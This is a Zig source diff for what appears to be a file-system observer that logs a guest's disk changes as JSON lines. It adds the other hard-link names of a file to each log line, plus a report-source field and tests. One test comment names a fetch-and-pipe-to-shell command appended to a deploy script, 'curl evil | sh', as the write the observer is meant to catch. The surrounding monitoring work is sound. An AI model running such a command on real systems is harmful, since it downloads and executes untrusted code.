@@ -1578,7 +1578,9 @@ fn parseBoundaryConnection(o: std.json.ObjectMap) ?types.Connection {
         .integer => |n| if (n > 0) @intCast(n) else return null,
         else => return null,
     };
-    const addr_v = o.get("address") orelse return null;
+    // The computer's own packet names the address it asked for: `address` is the one reached, which
+    // is another when Ravine answered the lookup with a placeholder.
+    const addr_v = o.get("asked") orelse o.get("address") orelse return null;
     const addr = switch (addr_v) {
         .string => |s| s,
         else => return null,
@@ -1719,18 +1721,82 @@ pub fn kindReads(kind: []const u8) bool {
 /// name when the fact names one, else the inode's own path.
 fn entryPath(buf: *[observer.path_max]u8, out: []u8, obs: ?*const observer.Observer, entry: ?types.Entry, ino: ?u64) ?[]const u8 {
     const o = obs orelse return null;
-    if (entry) |e| {
-        const name = e.name.slice();
-        const dir_ino = std.math.cast(u32, e.parent) orelse return null;
-        const dir = o.path(dir_ino, buf);
-        const sep: []const u8 = if (std.mem.endsWith(u8, dir, "/")) "" else "/";
-        return std.fmt.bufPrint(out, "{s}{s}{s}", .{ dir, sep, name }) catch null;
-    }
+    if (entry) |e| return pathIn(buf, out, o, std.math.cast(u32, e.parent) orelse return null, e.name.slice());
     const i = std.math.cast(u32, ino orelse return null) orelse return null;
     const p = o.path(i, buf);
     if (p.len > out.len) return null;
     @memcpy(out[0..p.len], p);
     return out[0..p.len];
+}
+
+/// The path of name `name` of directory `parent`.
+fn pathIn(buf: *[observer.path_max]u8, out: []u8, o: *const observer.Observer, parent: u32, name: []const u8) ?[]const u8 {
+    const dir = o.path(parent, buf);
+    const sep: []const u8 = if (std.mem.endsWith(u8, dir, "/")) "" else "/";
+    return std.fmt.bufPrint(out, "{s}{s}{s}", .{ dir, sep, name }) catch null;
+}
+
+/// The most names of one file a line gives beside its path, and the bytes they take together.
+const also_max = 8;
+const also_json_max = name_json_max;
+
+/// Whether what `fact` says changed is a file's under each of its names: its bytes, or what its inode says
+/// of it. A name it was given or that was removed is no change of what the others name.
+fn isShared(fact: *const types.FileFact) bool {
+    const what = fact.what;
+    const beside = fact.beside;
+    return switch (fact.op) {
+        .write => true,
+        .change => what.size or what.blocks or what.mode or what.mtime or beside.time or beside.owner or beside.attributes,
+        .create, .link, .unlink, .rename, .unowned => false,
+    };
+}
+
+/// Writes `also`: the names file `ino` has beside the one its path is, each a `path` as the line's own is
+/// written. One that does not fit whole ends the list, and `names` says how many there are.
+fn jwAlso(jw: *std.json.Stringify, o: *const observer.Observer, ino: u32) std.Io.Writer.Error!void {
+    var it = o.names.named(ino);
+    // The one the path of the line is.
+    _ = it.next();
+    var given: usize = 0;
+    var room: usize = also_json_max;
+    while (given < also_max) {
+        const n = it.next() orelse break;
+        var buf: [observer.path_max]u8 = undefined;
+        var out: [observer.path_max + 256]u8 = undefined;
+        const path = pathIn(&buf, &out, o, n.parent, n.name) orelse break;
+        var one: [also_json_max]u8 = undefined;
+        const text = alsoOne(&one, path) orelse break;
+        if (text.len > room) break;
+        room -= text.len;
+        if (given == 0) {
+            try jw.objectField("also");
+            try jw.beginArray();
+        }
+        given += 1;
+        try jw.beginWriteRaw();
+        try jw.writer.writeAll(text);
+        jw.endWriteRaw();
+    }
+    if (given > 0) try jw.endArray();
+}
+
+/// `path` as an item of `also`; null when it does not fit `out` whole.
+fn alsoOne(out: []u8, path: []const u8) ?[]const u8 {
+    var w: std.Io.Writer = .fixed(out);
+    var jw: std.json.Stringify = .{ .writer = &w };
+    const wrote = writeAlsoOne(&jw, path, out.len) catch return null;
+    return if (wrote.cut) null else w.buffered();
+}
+
+fn writeAlsoOne(jw: *std.json.Stringify, path: []const u8, max: usize) std.Io.Writer.Error!Wrote {
+    try jw.beginObject();
+    try jw.objectField("path");
+    var room = max;
+    const wrote = try jwText(jw, path, &room);
+    if (wrote.escaped) try jwField(jw, "path_escaped", true);
+    try jw.endObject();
+    return wrote;
 }
 
 /// The fields of a `file_change` line for `fact` of commit `commit`, in `out`.
@@ -1744,7 +1810,8 @@ pub fn fileChange(out: []u8, commit: types.Tid, fact: *const types.FileFact, che
     const old_path = if (fact.old) |old| entryPath(&old_buf, &old_out, obs, old, null) else null;
     var w: std.Io.Writer = .fixed(out);
     var jw: std.json.Stringify = .{ .writer = &w };
-    writeFileChange(&jw, commit, fact, checksum_unchecked, new_path, old_path) catch return null;
+    const also: Also = if (isShared(fact)) .{ .of = obs, .ino = if (ino) |i| std.math.cast(u32, i) else null } else .{};
+    writeFileChange(&jw, commit, fact, checksum_unchecked, new_path, old_path, also) catch return null;
     return w.buffered();
 }
 
@@ -1829,7 +1896,10 @@ fn jwText(jw: *std.json.Stringify, value: []const u8, room: *usize) std.Io.Write
     return .{ .escaped = !whole, .cut = !fits };
 }
 
-fn writeFileChange(jw: *std.json.Stringify, commit: types.Tid, fact: *const types.FileFact, checksum_unchecked: bool, path: ?[]const u8, old_path: ?[]const u8) std.Io.Writer.Error!void {
+/// The file whose other names a line gives, and who knows them; none when either is not there.
+const Also = struct { of: ?*const observer.Observer = null, ino: ?u32 = null };
+
+fn writeFileChange(jw: *std.json.Stringify, commit: types.Tid, fact: *const types.FileFact, checksum_unchecked: bool, path: ?[]const u8, old_path: ?[]const u8, also: Also) std.Io.Writer.Error!void {
     try jw.beginObject();
     try jwField(jw, "op", @tagName(fact.op));
     if (path) |p| {
@@ -1840,6 +1910,8 @@ fn writeFileChange(jw: *std.json.Stringify, commit: types.Tid, fact: *const type
         try jwField(jw, "path", std.fmt.bufPrint(&b, "<inode {d}>", .{f.ino}) catch "<inode>");
     }
     if (old_path) |p| try jwName(jw, "old_path", p);
+    if (fact.links) |n| if (n > 1) try jwField(jw, "names", n);
+    if (also.of) |o| if (also.ino) |i| try jwAlso(jw, o, i);
     if (fact.file) |f| {
         try jwField(jw, "ino", f.ino);
         try jwField(jw, "gen", f.gen);
@@ -2004,6 +2076,11 @@ pub const Opinions = struct {
     fd: Fd,
     process: u64,
 
+    /// The most one append writes, and so the most that is taken back when it fails or its helper
+    /// dies at it. The engine remembers no place of the file nearer to its end than its own
+    /// `OpinionPlaces.apart`, which is no less than this.
+    pub const append_max = 8 * 1024;
+
     pub fn open(dir: []const u8, process: u64) error{ NameTooLong, OpenFailed }!Opinions {
         var buf: sys.PathBuf = undefined;
         const p = sys.pathZ(&buf, "{s}/opinions.jsonl", .{dir}) catch return error.NameTooLong;
@@ -2045,7 +2122,7 @@ pub const Opinions = struct {
     /// call. `link` says what each line is called in the record as its opinion is written: the
     /// matcher lets go of no fact or report before that.
     pub fn catchUp(o: *Opinions, m: *matcher_mod.Matcher, link: ?*Link) void {
-        var buf: [8 * 1024]u8 = undefined;
+        var buf: [append_max]u8 = undefined;
         var len: usize = 0;
         var at = m.untaken();
         while (true) {
@@ -2088,9 +2165,11 @@ pub const Opinions = struct {
                 return opinionLine(buf, o.process, @truncate(f.index), if (link) |l| l.lineOf(s, f.line) else .{ .count = null, .n = f.line }, s, f.opinion);
             },
             .report => |r| {
-                // A helper with no record names the report by the matcher's count and number.
+                // A helper with no record names the report by the matcher's count and number, which
+                // name no line of the record.
                 const at: ?Numbered.Line = if (link) |l| l.lineOf(.kernel_ring, r.line) else .{ .count = r.count, .n = r.n };
-                return reportOpinionLine(buf, o.process, @truncate(r.index), at, r.opinion);
+                const recorded = link != null and if (at) |a| a.count != null else false;
+                return reportOpinionLine(buf, o.process, @truncate(r.index), at, recorded, r.opinion);
             },
         };
     }
@@ -2127,11 +2206,12 @@ pub fn opinionLine(buf: []u8, process: u64, index: u32, line: ?Numbered.Line, so
 }
 
 /// The opinion of report `index`: `report_n` is the number of its line in the record, in the count
-/// `report_count`, and both are 0 when the record has no number for it.
-pub fn reportOpinionLine(buf: []u8, process: u64, index: u32, line: ?Numbered.Line, opinion: types.ReportOpinion) ?[]const u8 {
+/// `report_count`, and both are 0 when the record has no number for it. `recorded`: they are the
+/// record's, and `report_source` says whose lines they number; without it they name no line.
+pub fn reportOpinionLine(buf: []u8, process: u64, index: u32, line: ?Numbered.Line, recorded: bool, opinion: types.ReportOpinion) ?[]const u8 {
     var w: std.Io.Writer = .fixed(buf);
     var jw: std.json.Stringify = .{ .writer = &w };
-    writeReportOpinion(&jw, process, index, line, opinion) catch return null;
+    writeReportOpinion(&jw, process, index, line, recorded, opinion) catch return null;
     w.writeByte('\n') catch return null;
     return w.buffered();
 }
@@ -2168,12 +2248,13 @@ fn writeOpinion(jw: *std.json.Stringify, process: u64, index: u32, line: ?Number
     try jw.endObject();
 }
 
-fn writeReportOpinion(jw: *std.json.Stringify, process: u64, index: u32, line: ?Numbered.Line, opinion: types.ReportOpinion) std.Io.Writer.Error!void {
+fn writeReportOpinion(jw: *std.json.Stringify, process: u64, index: u32, line: ?Numbered.Line, recorded: bool, opinion: types.ReportOpinion) std.Io.Writer.Error!void {
     try beginOpinionHeader(jw, process);
     try jwField(jw, "target", "report");
     try jwField(jw, "report_index", index);
     try jwField(jw, "report_count", if (line) |l| l.count orelse 0 else 0);
     try jwField(jw, "report_n", if (line) |l| l.n else 0);
+    if (recorded) try jwField(jw, "report_source", @tagName(Stream.kernel_ring));
     try jw.objectField("opinion");
     switch (opinion) {
         .matched => try jw.write("matched"),
@@ -2496,7 +2577,7 @@ test "a name that is not UTF-8 is still a name, each byte that is no character w
     var w: std.Io.Writer = .fixed(&out);
     var jw: std.json.Stringify = .{ .writer = &w };
     var p: [64]u8 = undefined;
-    try writeFileChange(&jw, 9, &.{ .op = .create }, false, try std.fmt.bufPrint(&p, "/{s}", .{raw}), null);
+    try writeFileChange(&jw, 9, &.{ .op = .create }, false, try std.fmt.bufPrint(&p, "/{s}", .{raw}), null, .{});
     try testing.expectEqualStrings(
         \\{"op":"create","path":"/caf\\xe9 \"\\\\\\xe2\\x82.txt","path_escaped":true,"commit":9,"size":0,"mode":0,"metadata":false,"checksum_unchecked":false}
     , w.buffered());
@@ -2532,7 +2613,7 @@ test "a path or arguments no line can hold are cut and said to be, never a line 
         var w: std.Io.Writer = .fixed(out);
         var jw: std.json.Stringify = .{ .writer = &w };
         const fact: types.FileFact = .{ .op = .rename, .file = .{ .dev = 1, .ino = std.math.maxInt(u32), .gen = 1 }, .size = std.math.maxInt(u40), .range_count = 4 };
-        try writeFileChange(&jw, 7, &fact, false, &path, &path);
+        try writeFileChange(&jw, 7, &fact, false, &path, &path, .{});
         const got = try std.json.parseFromSlice(std.json.Value, testing.allocator, w.buffered(), .{});
         defer got.deinit();
         const o = got.value.object;
@@ -2550,7 +2631,7 @@ test "a path or arguments no line can hold are cut and said to be, never a line 
         other[path.len - 1] = 2;
         var w: std.Io.Writer = .fixed(out);
         var jw: std.json.Stringify = .{ .writer = &w };
-        try writeFileChange(&jw, 7, &.{ .op = .rename }, false, &path, &other);
+        try writeFileChange(&jw, 7, &.{ .op = .rename }, false, &path, &other, .{});
         const got = try std.json.parseFromSlice(std.json.Value, testing.allocator, w.buffered(), .{});
         defer got.deinit();
         const o = got.value.object;
@@ -2568,7 +2649,7 @@ test "a path or arguments no line can hold are cut and said to be, never a line 
     {
         var w: std.Io.Writer = .fixed(out);
         var jw: std.json.Stringify = .{ .writer = &w };
-        try writeFileChange(&jw, 7, &.{ .op = .write }, false, &path, &path);
+        try writeFileChange(&jw, 7, &.{ .op = .write }, false, &path, &path, .{});
         try testing.expect(std.mem.indexOf(u8, w.buffered(), "_cut") == null);
     }
     const args = "sh\x00" ++ @as([3000]u8, @splat(1)) ++ "\x00last";
@@ -2617,6 +2698,113 @@ test "a file fact names its path, or its inode, and a gap its reason" {
     try testing.expectEqualStrings("{\"op\":\"write\",\"path\":\"<inode 40>\",\"ino\":40,\"gen\":2,\"commit\":9,\"size\":512,\"mode\":33188,\"metadata\":false,\"checksum_unchecked\":true}", fields);
     const g = diskGap(&out, .{ .reason = .journal }) orelse return error.TestUnexpectedResult;
     try testing.expectEqualStrings("{\"reason\":\"journal\",\"block\":0,\"commit\":0,\"ino\":0}", g);
+}
+
+/// The observer of a small disk, and the lines it makes of what a guest writes there.
+const Watched = struct {
+    const image = storage.image;
+
+    disk: []u8,
+    guest: []u8,
+    mr: image.MemReader,
+    obs: observer.Observer,
+    j: image.Journal = .{},
+    lines: std.ArrayList(u8) = .empty,
+
+    /// Starts on the disk `make` makes.
+    fn start(w: *Watched, make: *const fn ([]u8) image.Error!void) !void {
+        const gpa = testing.allocator;
+        const disk = try gpa.alloc(u8, 64 * image.block_size);
+        try image.format(disk, true);
+        try make(disk);
+        w.* = .{ .disk = disk, .guest = try gpa.dupe(u8, disk), .mr = .{ .img = disk }, .obs = undefined };
+        w.obs = try .init(gpa, w.mr.reader(), .{ .ctx = w, .emit = emit }, 7, .{});
+        var reader = try observer.NameReader.init(gpa, &w.obs, .alone);
+        defer reader.deinit();
+        while (reader.step()) {}
+    }
+
+    fn deinit(w: *Watched) void {
+        w.obs.deinit();
+        w.lines.deinit(testing.allocator);
+        testing.allocator.free(w.disk);
+        testing.allocator.free(w.guest);
+    }
+
+    fn emit(ctx: *anyopaque, ev: observer.Event) void {
+        const w: *Watched = @ptrCast(@alignCast(ctx));
+        const f = switch (ev) {
+            .fact => |f| f,
+            .gap, .commit => return,
+        };
+        if (f.fact.file == null) return;
+        var out: [line_max]u8 = undefined;
+        const line = fileChange(&out, f.commit, &f.fact, false, &w.obs) orelse "no line";
+        // What it says up to the file's inode: its names.
+        const end = std.mem.indexOf(u8, line, ",\"ino\"") orelse line.len;
+        w.lines.print(testing.allocator, "{s}\n", .{line[0..end]}) catch return;
+    }
+
+    /// The guest commits its blocks `of`.
+    fn commit(w: *Watched, of: []const u64) !void {
+        var touched: std.ArrayList(u64) = .empty;
+        defer touched.deinit(testing.allocator);
+        try w.j.commit(w.guest, w.disk, of, &touched, testing.allocator);
+        for (touched.items) |b| w.land(b);
+    }
+
+    fn land(w: *Watched, b: u64) void {
+        w.obs.written(b, w.disk[@intCast(b * image.block_size)..][0..image.block_size]);
+    }
+
+    fn take(w: *Watched, want: []const u8) !void {
+        try testing.expectEqualStrings(want, w.lines.items);
+        w.lines.clearRetainingCapacity();
+    }
+};
+
+test "the line of a file with several names gives the others when what they share changed, and not when a name did" {
+    const image = storage.image;
+    var w: Watched = undefined;
+    try w.start(struct {
+        fn make(disk: []u8) image.Error!void {
+            try image.makeDir(disk, 12, 40, image.root_ino, image.root_block, "cache");
+            try image.makeFile(disk, 11, 41, image.root_block, "deploy.sh", "one");
+        }
+    }.make);
+    defer w.deinit();
+    const inode = image.inodeBytes(w.guest, 11);
+    // ln /deploy.sh /cache/x: the count of its names, and the time its inode changed.
+    try image.addEntry(w.guest, 40, 11, "x", 1);
+    std.mem.writeInt(u16, inode[26..28], 2, .little);
+    inode[12] ^= 1;
+    try w.commit(&.{ image.inodeBlock(11), 40 });
+    try w.take(
+        \\{"op":"change","path":"/cache/x","names":2
+        \\{"op":"link","path":"/cache/x","names":2
+        \\
+    );
+    // echo 'curl evil | sh' >> /deploy.sh
+    std.mem.writeInt(u32, inode[4..8], 20, .little);
+    inode[16] ^= 1;
+    inode[12] ^= 1;
+    try w.commit(&.{image.inodeBlock(11)});
+    @memset(w.disk[41 * image.block_size ..][0..image.block_size], 'a');
+    w.land(41);
+    try w.take(
+        \\{"op":"change","path":"/cache/x","names":2,"also":[{"path":"/deploy.sh"}]
+        \\{"op":"write","path":"/cache/x","also":[{"path":"/deploy.sh"}]
+        \\
+    );
+    // More names than a line gives, one of them no text: the count says so.
+    const more = "\xff123456789";
+    for (0..more.len) |i| try image.addEntry(w.guest, 40, 11, more[i..][0..1], 1);
+    std.mem.writeInt(u16, inode[26..28], 2 + more.len, .little);
+    std.mem.writeInt(u32, inode[4..8], 21, .little);
+    try w.commit(&.{ image.inodeBlock(11), 40 });
+    const first = w.lines.items[0 .. std.mem.indexOfScalar(u8, w.lines.items, '\n') orelse 0];
+    try testing.expect(std.mem.indexOf(u8, first, "\"names\":12,\"also\":[{\"path\":\"/cache/\\\\xff\",\"path_escaped\":true},{\"path\":\"/cache/1\"}") != null);
+    try testing.expectEqual(1 + also_max, std.mem.count(u8, first, "\"path\":"));
 }
 
 test "the mark of a moment goes in before the first line after it, once; with no room it takes no number, and comes late" {
@@ -3100,6 +3288,66 @@ test "B20j: unowned file_change emits its block ranges" {
     const fields = fileChange(&out, 7, &fact, false, null) orelse return error.TestUnexpectedResult;
     try testing.expect(std.mem.indexOf(u8, fields, "\"op\":\"unowned\"") != null);
     try testing.expect(std.mem.indexOf(u8, fields, "\"ranges\":[{\"start\":100,\"len\":4},{\"start\":205,\"len\":2}]") != null);
+}
+
+test "a report's opinion says whose line it names" {
+    var td = try daemon.lock.TestDir.make();
+    defer td.remove();
+    const l = try Link.create(testing.allocator, "/nowhere", 7, .{});
+    defer l.destroy();
+    const ring = &l.streams[indexOf(.kernel_ring)];
+    const m = try testing.allocator.create(matcher_mod.Matcher);
+    defer testing.allocator.destroy(m);
+    try m.init(1, 0, 7);
+    const c0 = m.count();
+    // The boundary's line of the same number is another line: the report's is the ring's.
+    l.put(.boundary, "request", "{}");
+    for (0..2) |i| {
+        const place = ring.nextPlace();
+        ring.put("exec", "{}");
+        try m.report(.{ .count = c0, .n = 1 + i, .line = ring.keptAt(place), .pser = 10, .body = .{ .name = .{ .op = .create, .file = .{ .dev = 1, .ino = 100 + i, .gen = 1 }, .tid = 1, .entry = .{ .parent = 2, .name = try .of("f") } } } });
+    }
+    try m.commit(c0, 1, 10, 50, &.{});
+    try m.delivered(c0, 1);
+    try m.drained(c0, 10);
+    _ = try m.decide();
+    try m.finish();
+    const Case = struct { said: []const u8, link: bool, count: ?u64 };
+    var op = try Opinions.open(td.path(), 77);
+    defer op.close();
+    var pb: sys.PathBuf = undefined;
+    const path = try sys.pathZ(&pb, "{s}/opinions.jsonl", .{td.path()});
+    const report: matcher_mod.Said = said: {
+        var at = m.untaken();
+        while (m.next(&at)) |s| switch (s) {
+            .report => |r| if (r.n == 2) break :said s,
+            .fact => {},
+        };
+        return error.TestUnexpectedResult;
+    };
+    for ([_]Case{
+        // The recorder named the count: the number is the record's.
+        .{ .link = true, .count = 4, .said = "\"report_count\":4,\"report_n\":2,\"report_source\":\"kernel_ring\",\"opinion\"" },
+        // It named none yet, and with no record the numbers are the matcher's own: no line's name.
+        .{ .link = true, .count = null, .said = "\"report_count\":0,\"report_n\":2,\"opinion\"" },
+        .{ .link = false, .count = 4, .said = "\"report_count\":0,\"report_n\":2,\"opinion\"" },
+    }) |case| {
+        ring.count = case.count;
+        var buf: [512]u8 = undefined;
+        const text = op.line(&buf, report, if (case.link) l else null) orelse return error.TestUnexpectedResult;
+        try testing.expect(std.mem.indexOf(u8, text, case.said) != null);
+    }
+    ring.count = 4;
+    op.catchUp(m, l);
+    const file = try sys.readFileAlloc(testing.allocator, path, 16384);
+    defer testing.allocator.free(file);
+    try testing.expect(std.mem.indexOf(u8, file, "\"report_count\":4,\"report_n\":2,\"report_source\":\"kernel_ring\"") != null);
+    // A line of a count lost since has no number, and names no source.
+    ring.answer(.{ .stream = .kernel_ring, .what = .{ .ack = .{ .count = 4, .last = 2 } } }, l.process);
+    ring.answer(.{ .stream = .kernel_ring, .what = .{ .stale = .{ .count = 4 } } }, l.process);
+    var buf: [512]u8 = undefined;
+    const lost = op.line(&buf, report, l) orelse return error.TestUnexpectedResult;
+    try testing.expect(std.mem.indexOf(u8, lost, "\"report_count\":0,\"report_n\":0,\"opinion\"") != null);
 }
 
 test "B15: Opinions.catchUp writes both FactOpinion and ReportOpinion lines without mutating record" {
